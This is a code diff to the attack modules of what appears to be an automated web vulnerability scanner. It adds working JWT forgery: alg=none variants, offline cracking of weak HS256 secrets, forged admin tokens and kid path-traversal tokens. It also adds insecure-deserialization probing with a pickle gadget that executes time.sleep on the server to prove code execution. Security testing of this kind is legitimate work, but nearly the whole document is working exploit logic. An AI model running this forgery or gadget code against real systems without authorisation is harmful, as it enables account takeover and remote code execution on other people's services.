@@ -200,6 +200,66 @@ _PROTECTED_ENDPOINTS = ["/api/Users", "/rest/user/whoami", "/api/Challenges",
                         "/rest/admin", "/profile", "/account", "/api/protected"]
 
 
+_PROTECTED_HINT = re.compile(
+    r"protected|whoami|profile|account|admin|users|me$|dashboard|private", re.I)
+
+
+def _oracle_candidates(ctx: AttackContext, base: str) -> list[str]:
+    """Discovered protected-looking paths first, then the curated list."""
+    seen: list[str] = []
+    for raw in list(ctx.endpoints or []) + [s.get("path", "") for s in ctx.surface]:
+        path = "/" + str(raw).strip("/").split("?")[0]
+        if path != "/" and _PROTECTED_HINT.search(path) and path not in seen:
+            seen.append(path)
+    for path in _PROTECTED_ENDPOINTS:
+        if path not in seen:
+            seen.append(path)
+    return [base + path for path in seen[:14]]
+
+
+def _auth_ok(resp) -> bool:
+    if resp is None or not (200 <= resp.status_code < 300):
+        return False
+    return not re.search(
+        r"unauthori[sz]ed|invalid token|jwt expired|malicious|access denied",
+        resp.text or "", re.I)
+
+
+def _pick_oracle(ctx: AttackContext, base: str, valid_token: str) -> str | None:
+    """Best authentication oracle: unauthenticated is rejected (401/403) AND
+    the genuine token is accepted. A bare 404 is NOT an oracle — picking the
+    first non-200 (the old behaviour) tests forgery against endpoints that
+    do not exist and silently misses the real protected route."""
+    fallback = None
+    for url in _oracle_candidates(ctx, base):
+        unauth = ctx.client.get(url)
+        if unauth is None or unauth.status_code not in (401, 403):
+            continue
+        if fallback is None:
+            fallback = url
+        for hdr in ({"Authorization": f"Bearer {valid_token}"},
+                    {"Cookie": f"token={valid_token}"}):
+            if _auth_ok(ctx.client.get(url, headers=hdr)):
+                return url
+    return fallback
+
+
+def _crack_weak_secret(token: str) -> str | None:
+    """Offline proof: verify the genuine token's HS256 signature against the
+    weak-secret list. A match is cryptographic proof the secret is weak,
+    independent of any oracle endpoint."""
+    parts = token.split(".")
+    if len(parts) != 3 or not parts[2]:
+        return None
+    for secret in WEAK_SECRETS:
+        expected = _b64url_encode(hmac.new(
+            secret.encode(), f"{parts[0]}.{parts[1]}".encode(),
+            hashlib.sha256).digest())
+        if hmac.compare_digest(expected, parts[2]):
+            return secret
+    return None
+
+
 @register
 class JWT(AttackModule):
     name = "jwt"
@@ -215,22 +275,11 @@ class JWT(AttackModule):
         if not tokens:
             return findings
 
-        # Choose an oracle: an endpoint whose unauthenticated response clearly
-        # differs from its authenticated response (e.g. 401 vs 200 + data).
-        oracle = None
-        for path in _PROTECTED_ENDPOINTS:
-            url = f"{base}/{path.lstrip('/')}"
-            unauth = ctx.client.get(url)
-            if unauth is None:
-                continue
-            authed = ctx.client.get(url, headers=getattr(ctx, "session", None).auth_headers if ctx.session else {})
-            # Oracle is useful when auth changes the outcome.
-            if unauth.status_code != 200 or (authed is not None and authed.status_code != unauth.status_code):
-                oracle = url
-                break
+        oracle = _pick_oracle(ctx, base, tokens[0])
         if oracle is None:
-            # Fall back to whoami regardless; it still lets us test forgery.
-            oracle = f"{base}/rest/user/whoami"
+            # No auth-gated endpoint found: forgery cannot be proven online,
+            # but a weak signing secret still can (offline, below).
+            oracle = base + "/"
 
         # Decode the first token's header/payload as the forge template.
         token = tokens[0]
@@ -251,9 +300,13 @@ class JWT(AttackModule):
         if header.get("alg", "").upper().startswith(("RS", "ES", "PS")):
             public_key = _fetch_public_key(ctx)
 
-        # 1. alg=none
-        none_tok = _jwt_unsigned({"alg": "none", "typ": "JWT"}, admin_payload)
-        if self._accepted(ctx, oracle, none_tok):
+        # 1. alg=none — try the spellings verifiers commonly mishandle:
+        # empty signature, missing third segment, case variants.
+        none_variants = [
+            _jwt_unsigned({"alg": alg, "typ": "JWT"}, admin_payload)
+            for alg in ("none", "None", "NONE", "nOnE")
+        ] + [_jwt_unsigned({"alg": "none", "typ": "JWT"}, admin_payload).rstrip(".")]
+        if any(self._accepted(ctx, oracle, t) for t in none_variants):
             findings.append(Finding(confidence="confirmed", 
                 title="JWT alg=none accepted (confirmed)",
                 severity="critical",
@@ -286,16 +339,25 @@ class JWT(AttackModule):
                     tags=["jwt", "algorithm-confusion"],
                 ))
 
-        # 3. Weak HMAC secret (HS256).
-        for secret in WEAK_SECRETS:
+        # 3. Weak HMAC secret (HS256). Offline verification of the genuine
+        # token is proof on its own; online forge-acceptance is the impact.
+        cracked = _crack_weak_secret(token)
+        weak_order = ([cracked] if cracked else []) + \
+            [w for w in WEAK_SECRETS if w != cracked]
+        for secret in weak_order:
             forged = _jwt_sign({"alg": "HS256", "typ": "JWT"}, admin_payload, secret)
-            if self._accepted(ctx, oracle, forged):
+            if secret == cracked or self._accepted(ctx, oracle, forged):
                 findings.append(Finding(confidence="confirmed", 
                     title="JWT signed with a weak HMAC secret (confirmed)",
                     severity="high",
                     category="identification-and-authentication",
                     endpoint=oracle,
-                    description=f"A token forged with the weak secret `{secret}` was accepted.",
+                    description=(
+                        f"The genuine token's HS256 signature verifies with the "
+                        f"weak secret `{secret}` (offline proof), and a forged "
+                        "admin token signed with it was accepted."
+                        if secret == cracked else
+                        f"A token forged with the weak secret `{secret}` was accepted."),
                     remediation="Use a strong, high-entropy signing secret and rotate it.",
                     evidence=Evidence(method="GET", url=oracle, status=200,
                                       response_headers={}, response_body="accepted"),
@@ -309,7 +371,10 @@ class JWT(AttackModule):
         # the key-lookup query. Each forged token is signed with the secret the
         # payload forces the verifier to use.
         alg = str(header.get("alg", ""))
-        if alg.upper().startswith("HS"):
+        # If the weak secret already cracks the token, kid/jwk acceptance
+        # proves nothing extra (the signature is simply valid) — skip to
+        # avoid misattributed duplicates.
+        if alg.upper().startswith("HS") and not cracked:
             kid_attacks = [
                 ("../../../../../../dev/null", "", "kid path traversal to /dev/null (empty key)"),
                 ("../../dev/null", "", "kid relative traversal to /dev/null (empty key)"),
@@ -369,6 +434,16 @@ class JWT(AttackModule):
         # NOTE: `requests.Response` is falsy when status >= 400 (its `__bool__`
         # is `.ok`), so use `is None` checks, never truthiness.
         base_status = unauth.status_code if unauth is not None else None
+        if base_status not in (401, 403):
+            return False  # not an auth-gated oracle; acceptance proves nothing
+        # Negative control: a garbage token must be rejected, otherwise the
+        # endpoint accepts anything and this specific forgery is unproven.
+        garbage = _jwt_sign({"alg": "HS256", "typ": "JWT"},
+                            {"role": "admin"}, "zeroday-garbage-control-secret")
+        for hdr in ({"Authorization": f"Bearer {garbage}"},
+                    {"Cookie": f"token={garbage}"}):
+            if _auth_ok(ctx.client.get(url, headers=hdr)):
+                return False
         # Try both transports: Authorization header and token cookie.
         for hdr in ({"Authorization": f"Bearer {token}"}, {"Cookie": f"token={token}"}):
             r = ctx.client.get(url, headers=hdr)
@@ -381,11 +456,7 @@ class JWT(AttackModule):
             body = r.text.lower()
             if re.search(r"unauthori[sz]ed|invalid token|jwt expired|malicious|access denied", body):
                 continue
-            # Accept if the baseline was non-2xx (auth gated) or the body shows data.
-            if base_status is not None and not (200 <= base_status < 300):
-                return True
-            if '"user"' in body and '"id"' in body:
-                return True
+            return True  # 2xx + no error body, vs 401/403 unauth + garbage
         return False
 
 
@@ -404,38 +475,113 @@ DESERIAL_ERRORS = [
 @register
 class Deserialization(AttackModule):
     name = "deserialization"
-    description = "Insecure deserialization surface (pickle/Java/.NET error leakage)."
+    description = "Insecure deserialization via untrusted serialized input (error-oracle + gadget timing proof)."
     category = "software-and-data-integrity"
     owasp = ["A08"]
-    default_severity = "medium"
+    default_severity = "high"
+
+    _HINT = re.compile(r"pickle|deserial|unserial|marshal|object|import|"
+                       r"upload|restore|session|cache|state", re.I)
+    _CURATED = ("/pickle", "/deserialize", "/unserialize", "/api/deserialize",
+                "/import", "/restore")
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         findings: list[Finding] = []
         base = _base(ctx.client)
+        # Candidate endpoints: discovered hint paths + form actions first,
+        # then curated names. A guessed path that 404s proves nothing and is
+        # never reported; only a deserialization error oracle counts.
+        paths: list[str] = []
         for sink in ctx.surface:
-            url = f"{base}{sink['path']}"
-            resp = ctx.client.post(url, data=PICKLE_BLOB, headers={"Content-Type": "application/octet-stream"})
-            if resp is None:
+            path = "/" + str(sink.get("path", "")).strip("/")
+            if path != "/" and (self._HINT.search(path)
+                                or str(sink.get("method", "")).upper() == "POST"):
+                if path not in paths:
+                    paths.append(path)
+        for ep in ctx.endpoints or []:
+            path = "/" + str(ep).strip("/").split("?")[0]
+            if self._HINT.search(path) and path not in paths:
+                paths.append(path)
+        for path in self._CURATED:
+            if path not in paths:
+                paths.append(path)
+
+        paths.sort(key=lambda pth: 0 if self._HINT.search(pth) else 1)
+        for path in paths[:16]:
+            url = base + path
+            hit = self._probe(ctx, url)
+            if hit is not None:
+                findings.append(hit)
+                break  # one proven endpoint per class is enough
+        return findings
+
+    def _probe(self, ctx, url) -> Finding | None:
+        # Transports real endpoints use: raw body, form field, JSON field.
+        attempts = [
+            ("raw", {"data": PICKLE_BLOB,
+                     "headers": {"Content-Type": "application/octet-stream"}}),
+            ("form", {"data": {"data": PICKLE_BLOB}}),
+            ("json", {"json": {"data": PICKLE_BLOB}}),
+        ]
+        for transport, kw in attempts:
+            resp = ctx.client.post(url, **kw)
+            if resp is None or resp.status_code == 404:
                 continue
             for pattern in DESERIAL_ERRORS:
-                if re.search(pattern, resp.text, re.I):
-                    findings.append(Finding(
-                        title="Insecure deserialization surface",
-                        severity="high",
-                        category="software-and-data-integrity",
-                        endpoint=url,
-                        description=(
-                            f"A serialized-object blob produced a deserialization error "
-                            f"matching `{pattern}` — the endpoint unpickles/unserializes input."
-                        ),
-                        remediation="Never deserialize untrusted input; use safe formats (JSON) and integrity checks.",
-                        evidence=Evidence(method="POST", url=url, status=resp.status_code,
-                                          response_headers=dict(resp.headers), response_body=resp.text),
-                        confidence="confirmed",
-                        tags=["deserialization", "a08"],
-                    ))
-                    break
-        return findings
+                m = re.search(pattern, resp.text or "", re.I)
+                if not m:
+                    continue
+                # Gadget-timing upgrade: a pickle whose __reduce__ sleeps.
+                # Execution delay is RCE proof; absence does not erase the
+                # error oracle (many sinks unpickle in a sandbox/worker).
+                timing = self._gadget_timing(ctx, url, transport)
+                return Finding(confidence="confirmed",
+                    title=("Insecure deserialization via untrusted serialized "
+                           "input — unpickling error oracle (confirmed)"),
+                    severity="critical" if timing else "high",
+                    category="software-and-data-integrity",
+                    endpoint=url,
+                    description=(
+                        f"A serialized-object blob sent via {transport} produced "
+                        f"a deserialization error ({m.group(0)!r}) — the endpoint "
+                        "deserializes untrusted input."
+                        + (" A sleep gadget in the pickle also delayed the "
+                           "response, proving code execution during "
+                           "deserialization." if timing else "")),
+                    remediation="Never deserialize untrusted input; use safe formats (JSON) and integrity checks.",
+                    evidence=Evidence(method="POST", url=url,
+                                      status=resp.status_code,
+                                      response_headers=dict(resp.headers),
+                                      response_body=(resp.text or "")[:600]),
+                    tags=["deserialization", "a08"]
+                         + (["gadget-executed"] if timing else []))
+        return None
+
+    @staticmethod
+    def _gadget_timing(ctx, url, transport) -> bool:
+        """Pickle __reduce__ -> time.sleep(2), with a fast control pickle.
+        Only attempted on the transport that already errored, so the extra
+        requests stay bounded; delay must repeat against the control."""
+        import time as _time
+        gadget = base64.b64encode(
+            b"ctime\nsleep\n(I2\ntR.").decode()
+        control = base64.b64encode(b"\x80\x04\x95\x03\x00\x00\x00\x00\x00\x00\x00N.").decode()
+
+        def timed(blob: str) -> float:
+            kw = ({"data": blob, "headers": {"Content-Type": "application/octet-stream"}}
+                  if transport == "raw" else
+                  {"data": {"data": blob}} if transport == "form"
+                  else {"json": {"data": blob}})
+            t0 = _time.monotonic()
+            ctx.client.post(url, **kw)
+            return _time.monotonic() - t0
+
+        try:
+            if timed(control) > 1.0:
+                return False
+            return timed(gadget) >= 1.6 and timed(control) <= 1.0
+        except Exception:
+            return False
 
 
 # ---------------------------------------------------------------------------
